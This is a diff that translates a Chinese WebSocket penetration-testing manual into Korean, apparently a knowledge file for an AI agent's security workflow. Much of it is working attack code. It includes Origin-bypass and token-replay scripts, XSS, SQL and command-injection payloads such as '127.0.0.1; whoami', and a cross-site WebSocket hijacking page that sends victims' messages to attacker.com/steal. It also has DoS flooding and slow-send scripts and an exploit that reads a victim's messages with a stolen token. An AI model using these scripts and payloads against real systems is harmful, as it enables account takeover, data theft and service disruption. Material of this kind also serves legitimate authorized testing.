@@ -1,14 +1,14 @@
-> 结构：上半原有是主线（握手 / Origin / CSWSH / 注入）；下半补充加深（走私、Socket.IO）。短表没点名时先握手+越权消息。
+> 구조: 상반부의 기존 내용은 주 라인(핸드셰이크 / Origin / CSWSH / 인젝션); 하반부는 보충 심화(스머글링, Socket.IO). 짧은 표에서 지명하지 않으면 먼저 핸드셰이크+권한 초과 메시지.
 >
-> 与 `src-value-hunting` 冲突时以 rules 为准。仅 Origin 缺失、没有读到/改到他人数据 → 默认不写。
+> `src-value-hunting`과 충돌할 때는 rules를 기준으로 함. Origin 누락만 있고 타인 데이터를 읽거나 수정하지 못한 경우 → 기본적으로 작성하지 않음.
 
-## 一、原有知识库
+## 1. 기존 지식 베이스
 
-# WebSocket 安全测试手册
+# WebSocket 보안 테스트 매뉴얼
 
-## 一、WebSocket 基础
+## 1. WebSocket 기초
 
-### 1.1 WebSocket 握手
+### 1.1 WebSocket 핸드셰이크
 
 ```http
 GET /chat HTTP/1.1
@@ -25,41 +25,41 @@ Connection: Upgrade
 Sec-WebSocket-Accept: s3pPLMBiTxaQ9kYGzzhZRbK+xOo=
 ```
 
-### 1.2 识别 WebSocket
+### 1.2 WebSocket 식별
 
 ```bash
-# 从 JS 文件中查找
+# JS 파일에서 찾기
 grep -r "new WebSocket" *.js
 grep -r "ws://" *.js
 grep -r "wss://" *.js
 
-# 从网络请求中查找（使用 js-reverse MCP）
+# 네트워크 요청에서 찾기 (js-reverse MCP 사용)
 list_network_requests()
-# 查找 Upgrade: websocket 的请求
+# Upgrade: websocket 요청 찾기
 ```
 
 ---
 
-## 二、Origin 验证绕过
+## 2. Origin 검증 우회
 
-### 2.1 原理
+### 2.1 원리
 
 ```
-WebSocket 连接应验证 Origin 头，防止跨站攻击
+WebSocket 연결은 Origin 헤더를 검증하여 교차 사이트 공격을 방지해야 합니다
 
-正常: Origin: https://target.com → 允许
-攻击: Origin: https://attacker.com → 应拒绝
+정상: Origin: https://target.com → 허용
+공격: Origin: https://attacker.com → 거부되어야 함
 
-如果服务端不验证或验证不严格 → 跨站 WebSocket 劫持
+서버가 검증하지 않거나 엄격하게 검증하지 않으면 → 크로스 사이트 WebSocket 하이재킹
 ```
 
-### 2.2 测试方法
+### 2.2 테스트 방법
 
 ```python
 import websocket
 
 def test_origin_bypass(ws_url):
-    """测试 Origin 验证"""
+    """Origin 검증 테스트"""
     
     origins_to_test = [
         "https://attacker.com",
@@ -77,115 +77,115 @@ def test_origin_bypass(ws_url):
                 header=[f"Origin: {origin}"]
             )
             
-            print(f"[+] Origin 绕过成功: {origin}")
+            print(f"[+] Origin 우회 성공: {origin}")
             
-            # 尝试接收消息
+            # 메시지 수신 시도
             result = ws.recv()
-            print(f"    接收到: {result[:100]}")
+            print(f"    수신됨: {result[:100]}")
             
             ws.close()
             
         except Exception as e:
-            print(f"[-] Origin 被拒绝: {origin}")
-            print(f"    错误: {str(e)[:50]}")
+            print(f"[-] Origin 거부됨: {origin}")
+            print(f"    오류: {str(e)[:50]}")
 ```
 
-### 2.3 Bash 测试
+### 2.3 Bash 테스트
 
 ```bash
-# websocat 测试
+# websocat 테스트
 websocat -H "Origin: https://attacker.com" wss://target.com/chat
 
-# wscat 测试
+# wscat 테스트
 wscat -c wss://target.com/chat --origin https://attacker.com
 ```
 
 ---
 
-## 三、认证测试
+## 3. 인증 테스트
 
-### 3.1 认证方式
+### 3.1 인증 방식
 
 ```
-1. URL 参数: wss://target.com/chat?token=xxx
-2. Cookie: 握手时自动发送
-3. 自定义头: Sec-WebSocket-Protocol: token.xxx
-4. 首条消息: {"type": "auth", "token": "xxx"}
+1. URL 파라미터: wss://target.com/chat?token=xxx
+2. Cookie: 핸드셰이크 시 자동 전송
+3. 사용자 지정 헤더: Sec-WebSocket-Protocol: token.xxx
+4. 첫 번째 메시지: {"type": "auth", "token": "xxx"}
 ```
 
-### 3.2 测试认证缺失
+### 3.2 인증 누락 테스트
 
 ```python
 def test_ws_auth(ws_url):
-    """测试 WebSocket 认证"""
+    """WebSocket 인증 테스트"""
     
-    # 不带任何认证信息连接
+    # 인증 정보 없이 연결
     try:
         ws = websocket.create_connection(ws_url)
         
-        print("[!] 无需认证即可连接")
+        print("[!] 인증 없이 연결 가능")
         
-        # 尝试发送消息
+        # 메시지 전송 시도
         ws.send('{"type": "message", "content": "test"}')
         
-        # 接收响应
+        # 응답 수신
         result = ws.recv()
-        print(f"响应: {result}")
+        print(f"응답: {result}")
         
         ws.close()
         
     except Exception as e:
-        print(f"连接失败: {e}")
+        print(f"연결 실패: {e}")
 ```
 
-### 3.3 Token 重放测试
+### 3.3 Token 재전송 테스트
 
 ```python
 def test_token_replay(ws_url, old_token):
-    """测试 Token 是否可重放"""
+    """Token 재전송 가능 여부 테스트"""
     
-    # 使用已过期/已注销的 token
+    # 만료/폐기된 token 사용
     ws_url_with_token = f"{ws_url}?token={old_token}"
     
     try:
         ws = websocket.create_connection(ws_url_with_token)
-        print("[!] Token 可重放")
+        print("[!] Token 재전송 가능")
         ws.close()
     except:
-        print("[-] Token 不可重放")
+        print("[-] Token 재전송 불가")
 ```
 
 ---
 
-## 四、消息注入
+## 4. 메시지 주입
 
-### 4.1 JSON 注入
+### 4.1 JSON 주입
 
 ```python
 def test_message_injection(ws_url, token):
-    """测试消息注入"""
+    """테스트 메시지 주입"""
     
     ws = websocket.create_connection(f"{ws_url}?token={token}")
     
-    # 正常消息
+    # 정상 메시지
     normal_msg = '{"type": "message", "content": "Hello"}'
     ws.send(normal_msg)
     
-    # 注入测试
+    # 주입 테스트
     injection_payloads = [
         # XSS
         '{"type": "message", "content": "<script>alert(1)</script>"}',
         
-        # SQL 注入
+        # SQL 인젝션
         '{"type": "search", "query": "test\' OR \'1\'=\'1"}',
         
-        # 命令注入
+        # 명령어 인젝션
         '{"type": "ping", "host": "127.0.0.1; whoami"}',
         
-        # 类型混淆
+        # 타입 혼동
         '{"type": "message", "userId": {"$ne": null}}',
         
-        # 越权
+        # 권한 초과
         '{"type": "message", "targetUserId": "VICTIM_ID"}',
     ]
     
@@ -201,19 +201,19 @@ def test_message_injection(ws_url, token):
     ws.close()
 ```
 
-### 4.2 二进制消息注入
+### 4.2 바이너리 메시지 주입
 
 ```python
 def test_binary_injection(ws_url):
-    """测试二进制消息"""
+    """테스트 바이너리 메시지"""
     
     ws = websocket.create_connection(ws_url)
     
-    # 发送二进制数据
+    # 바이너리 데이터 전송
     binary_payloads = [
-        b"\x00\x00\x00\x01",  # 畸形数据
-        b"\xff" * 1000,       # 大量数据
-        b"A" * 10000,         # 超长数据
+        b"\x00\x00\x00\x01",  # 비정상 데이터
+        b"\xff" * 1000,       # 대량 데이터
+        b"A" * 10000,         # 매우 긴 데이터
     ]
     
     for payload in binary_payloads:
@@ -229,20 +229,20 @@ def test_binary_injection(ws_url):
 
 ---
 
-## 五、跨站 WebSocket 劫持（CSWSH）
+## 5. 크로스 사이트 WebSocket 하이재킹(CSWSH)
 
-### 5.1 原理
+### 5.1 원리
 
 ```
-类似 CSRF，但针对 WebSocket
+CSRF와 유사하지만 WebSocket을 대상으로 함
 
-1. 受害者访问攻击者网站
-2. 攻击者网站的 JS 连接到目标 WebSocket
-3. 浏览器自动发送受害者的 Cookie
-4. 攻击者通过 WebSocket 执行操作或窃取数据
+1. 피해자가 공격자 웹사이트를 방문
+2. 공격자 웹사이트의 JS가 대상 WebSocket에 연결
+3. 브라우저가 피해자의 Cookie를 자동으로 전송
+4. 공격자가 WebSocket을 통해 작업을 수행하거나 데이터를 탈취
 ```
 
-### 5.2 PoC 页面
+### 5.2 PoC 페이지
 
 ```html
 <!DOCTYPE html>
@@ -251,17 +251,17 @@ def test_binary_injection(ws_url):
     <title>CSWSH PoC</title>
 </head>
 <body>
-    <h1>跨站 WebSocket 劫持 PoC</h1>
+    <h1>교차 사이트 WebSocket 하이재킹 PoC</h1>
     <div id="output"></div>
     
     <script>
-        // 连接到目标 WebSocket
+        // 대상 WebSocket에 연결
         const ws = new WebSocket('wss://target.com/chat');
         
         ws.onopen = function() {
-            log('WebSocket 连接成功');
+            log('WebSocket 연결 성공');
             
-            // 发送消息
+            // 메시지 전송
             ws.send(JSON.stringify({
                 type: 'getMessages',
                 limit: 100
@@ -269,9 +269,9 @@ def test_binary_injection(ws_url):
         };
         
         ws.onmessage = function(event) {
-            log('收到消息: ' + event.data);
+            log('메시지 수신: ' + event.data);
             
-            // 将数据发送到攻击者服务器
+            // 데이터를 공격자 서버로 전송
             fetch('https://attacker.com/steal', {
                 method: 'POST',
                 body: event.data
@@ -279,7 +279,7 @@ def test_binary_injection(ws_url):
         };
         
         ws.onerror = function(error) {
-            log('错误: ' + error);
+            log('오류: ' + error);
         };
         
         function log(msg) {
@@ -290,45 +290,45 @@ def test_binary_injection(ws_url):
 </html>
 ```
 
-### 5.3 防护检测
+### 5.3 방어 검사
 
 ```python
 def test_cswsh_protection(ws_url):
-    """检测 CSWSH 防护"""
+    """CSWSH 보호 탐지"""
     
-    # 1. 检查是否验证 Origin
-    # 2. 检查是否使用 CSRF Token
-    # 3. 检查是否验证 Sec-WebSocket-Key
+    # 1. Origin 검증 여부 확인
+    # 2. CSRF Token 사용 여부 확인
+    # 3. Sec-WebSocket-Key 검증 여부 확인
     
-    # 从恶意 Origin 连接
+    # 악성 Origin에서 연결
     try:
         ws = websocket.create_connection(
             ws_url,
             header=["Origin: https://attacker.com"]
         )
-        print("[!] 无 CSWSH 防护（Origin 未验证）")
+        print("[!] CSWSH 보호 없음(Origin 미검증)")
         ws.close()
     except:
-        print("[+] 有 CSWSH 防护（Origin 验证）")
+        print("[+] CSWSH 보호 있음(Origin 검증)")
 ```
 
 ---
 
-## 六、信息泄露
+## 6. 정보 유출
 
-### 6.1 敏感数据泄露
+### 6.1 민감 데이터 유출
 
 ```python
 def monitor_ws_messages(ws_url, token):
-    """监控 WebSocket 消息，查找敏感信息"""
+    """WebSocket 메시지를 모니터링하여 민감 정보 탐색"""
     
     ws = websocket.create_connection(f"{ws_url}?token={token}")
     
     sensitive_patterns = [
-        r'\b\d{15,19}\b',  # 信用卡号
+        r'\b\d{15,19}\b',  # 신용카드 번호
         r'\b\d{3}-\d{2}-\d{4}\b',  # SSN
         r'\b[A-Za-z0-9._%+-]+@[A-Za-z0-9.-]+\.[A-Z|a-z]{2,}\b',  # Email
-        r'\b\d{11}\b',  # 手机号
+        r'\b\d{11}\b',  # 휴대폰 번호
         r'password',
         r'token',
         r'secret',
@@ -342,42 +342,42 @@ def monitor_ws_messages(ws_url, token):
             
             for pattern in sensitive_patterns:
                 if re.search(pattern, msg, re.IGNORECASE):
-                    print(f"[!] 发现敏感信息: {pattern}")
-                    print(f"    消息: {msg[:200]}")
+                    print(f"[!] 민감한 정보 발견: {pattern}")
+                    print(f"    메시지: {msg[:200]}")
         except:
             break
     
     ws.close()
 ```
 
-### 6.2 使用 js-reverse MCP 分析
+### 6.2 js-reverse MCP를 사용한 분석
 
 ```python
-# 使用 js-reverse MCP 的 get_websocket_messages
-# 获取所有 WebSocket 消息
+# js-reverse MCP의 get_websocket_messages 사용
+# 모든 WebSocket 메시지 가져오기
 
-# 1. 打开目标页面
-# 2. 触发 WebSocket 连接
-# 3. 调用 get_websocket_messages()
-# 4. 分析消息内容
+# 1. 대상 페이지 열기
+# 2. WebSocket 연결 트리거
+# 3. get_websocket_messages() 호출
+# 4. 메시지 내용 분석
 ```
 
 ---
 
-## 七、DoS 攻击
+## 7. DoS 공격
 
-### 7.1 大量连接
+### 7.1 대량 연결
 
 ```python
 import threading
 
 def dos_connections(ws_url, count=1000):
-    """DoS: 大量连接"""
+    """DoS: 대량 연결"""
     
     def connect():
         try:
             ws = websocket.create_connection(ws_url)
-            # 保持连接
+            # 연결 유지
             while True:
                 ws.recv()
         except:
@@ -393,36 +393,36 @@ def dos_connections(ws_url, count=1000):
         t.join()
 ```
 
-### 7.2 大消息攻击
+### 7.2 대용량 메시지 공격
 
 ```python
 def dos_large_message(ws_url):
-    """DoS: 发送超大消息"""
+    """DoS: 매우 큰 메시지 전송"""
     
     ws = websocket.create_connection(ws_url)
     
-    # 发送 10MB 消息
+    # 10MB 메시지 전송
     large_msg = "A" * (10 * 1024 * 1024)
     ws.send(large_msg)
     
     ws.close()
 ```
 
-### 7.3 慢速攻击
+### 7.3 저속 공격
 
 ```python
 def dos_slow_send(ws_url):
-    """DoS: 慢速发送"""
+    """DoS: 느린 전송"""
     
     import socket
     import ssl
     import time
     
-    # 建立 TCP 连接
+    # TCP 연결 설정
     sock = socket.create_connection(('target.com', 443))
     sock = ssl.wrap_socket(sock)
     
-    # 发送 WebSocket 握手（慢速）
+    # WebSocket 핸드셰이크 전송(저속)
     handshake = (
         "GET /chat HTTP/1.1\r\n"
         "Host: target.com\r\n"
@@ -433,7 +433,7 @@ def dos_slow_send(ws_url):
         "\r\n"
     )
     
-    # 每秒发送 1 字节
+    # 초당 1바이트 전송
     for byte in handshake.encode():
         sock.send(bytes([byte]))
         time.sleep(1)
@@ -443,45 +443,45 @@ def dos_slow_send(ws_url):
 
 ---
 
-## 八、测试工具
+## 8. 테스트 도구
 
 ### 8.1 websocat
 
 ```bash
-# 安装
+# 설치
 # Linux: wget https://github.com/vi/websocat/releases/download/v1.11.0/websocat_linux64
 # macOS: brew install websocat
 
-# 连接 WebSocket
+# WebSocket 연결
 websocat wss://target.com/chat
 
-# 带自定义头
+# 사용자 정의 헤더 포함
 websocat -H "Origin: https://attacker.com" wss://target.com/chat
 
-# 发送文件内容
+# 파일 내용 전송
 cat payload.json | websocat wss://target.com/chat
 
-# 保存接收的消息
+# 수신한 메시지 저장
 websocat wss://target.com/chat > messages.txt
 ```
 
 ### 8.2 wscat
 
 ```bash
-# 安装
+# 설치
 npm install -g wscat
 
-# 连接
+# 연결
 wscat -c wss://target.com/chat
 
-# 带 Origin
+# Origin 포함
 wscat -c wss://target.com/chat --origin https://attacker.com
 
-# 带自定义头
+# 사용자 정의 헤더 포함
 wscat -c wss://target.com/chat -H "Authorization: Bearer TOKEN"
 ```
 
-### 8.3 Python websockets 库
+### 8.3 Python websockets 라이브러리
 
 ```python
 import asyncio
@@ -491,78 +491,78 @@ async def test_websocket():
     uri = "wss://target.com/chat"
     
     async with websockets.connect(uri) as websocket:
-        # 发送消息
+        # 메시지 전송
         await websocket.send('{"type": "message", "content": "test"}')
         
-        # 接收消息
+        # 메시지 수신
         response = await websocket.recv()
-        print(f"收到: {response}")
+        print(f"수신: {response}")
 
 asyncio.run(test_websocket())
 ```
 
 ---
 
-## 九、实战测试流程
+## 9. 실전 테스트 절차
 
-### 9.1 信息收集
-
-```
-1. 找到 WebSocket 端点（从 JS 文件或网络请求）
-2. 分析握手过程（认证方式、Origin 检查）
-3. 分析消息格式（JSON/二进制/文本）
-4. 识别消息类型（auth/message/command/subscribe）
-```
-
-### 9.2 安全测试
+### 9.1 정보 수집
 
 ```
-1. Origin 验证测试
-2. 认证测试（无认证/弱认证/Token 重放）
-3. 消息注入测试（XSS/SQL/命令注入）
-4. 越权测试（访问他人消息/房间）
-5. CSWSH 测试
-6. 信息泄露测试
-7. DoS 测试（谨慎）
+1. WebSocket 엔드포인트 찾기 (JS 파일 또는 네트워크 요청에서)
+2. 핸드셰이크 과정 분석 (인증 방식, Origin 검사)
+3. 메시지 형식 분석 (JSON/바이너리/텍스트)
+4. 메시지 유형 식별 (auth/message/command/subscribe)
 ```
 
-### 9.3 PoC 编写
+### 9.2 보안 테스트
+
+```
+1. Origin 검증 테스트
+2. 인증 테스트 (인증 없음/약한 인증/Token 재전송)
+3. 메시지 주입 테스트 (XSS/SQL/명령 주입)
+4. 권한 우회 테스트(다른 사람 메시지/방 접근)
+5. CSWSH 테스트
+6. 정보 유출 테스트
+7. DoS 테스트(주의)
+```
+
+### 9.3 PoC 작성
 
 ```python
-# 完整 PoC 示例
+# 전체 PoC 예제
 import websocket
 import json
 
 def exploit_websocket():
-    """WebSocket 漏洞利用 PoC"""
+    """WebSocket 취약점 익스플로잇 PoC"""
     
-    # 1. 连接（绕过 Origin 检查）
+    # 1. 연결(Origin 검사 우회)
     ws = websocket.create_connection(
         "wss://target.com/chat",
         header=["Origin: https://attacker.com"]
     )
     
-    print("[+] WebSocket 连接成功（Origin 验证绕过）")
+    print("[+] WebSocket 연결 성공(Origin 검증 우회)")
     
-    # 2. 认证（如果需要）
+    # 2. 인증(필요한 경우)
     auth_msg = json.dumps({
         "type": "auth",
         "token": "STOLEN_TOKEN"
     })
     ws.send(auth_msg)
     
-    # 3. 越权访问他人消息
+    # 3. 타인 메시지 무단 접근
     get_messages = json.dumps({
         "type": "getMessages",
         "userId": "VICTIM_ID"
     })
     ws.send(get_messages)
     
-    # 4. 接收响应
+    # 4. 응답 수신
     response = ws.recv()
-    print(f"[+] 获取到受害者消息: {response}")
+    print(f"[+] 피해자 메시지 획득: {response}")
     
-    # 5. 关闭连接
+    # 5. 연결 종료
     ws.close()
 
 exploit_websocket()
@@ -570,46 +570,46 @@ exploit_websocket()
 
 ---
 
-## 十、防护检测
+## 10. 방어 탐지
 
 ```python
-# 检测是否有安全防护
+# 보안 보호 기능 감지
 
-# 1. Origin 验证
-# 特征: 非白名单 Origin 被拒绝
+# 1. Origin 검증
+# 특징: 화이트리스트 외 Origin 거부됨
 
-# 2. 认证要求
-# 特征: 无 Token 无法连接或接收消息
+# 2. 인증 요구 사항
+# 특징: Token이 없으면 연결하거나 메시지를 수신할 수 없음
 
-# 3. 速率限制
-# 特征: 短时间大量消息被限制
+# 3. 속도 제한
+# 특징: 짧은 시간에 많은 메시지가 제한됨
 
-# 4. 消息验证
-# 特征: 恶意消息被过滤或拒绝
+# 4. 메시지 검증
+# 특징: 악성 메시지가 필터링되거나 거부됨
 
 # 5. CSRF Token
-# 特征: 握手时需要 CSRF Token
+# 특징: 핸드셰이크 시 CSRF Token이 필요함
 ```
 
 ---
 
-## 十二、参考资源
+## 12. 참고 리소스
 
 ```
-# WebSocket 安全
+# WebSocket 보안
 https://portswigger.net/web-security/websockets
 
 # CSWSH
 https://christian-schneider.net/CrossSiteWebSocketHijacking.html
 
-# WebSocket 工具
+# WebSocket 도구
 https://github.com/vi/websocat
 https://github.com/websockets/wscat
 ```
 
 ---
 
-## 二、补充：websocket
+## 2. 보충: websocket
 
 ### websocket
 
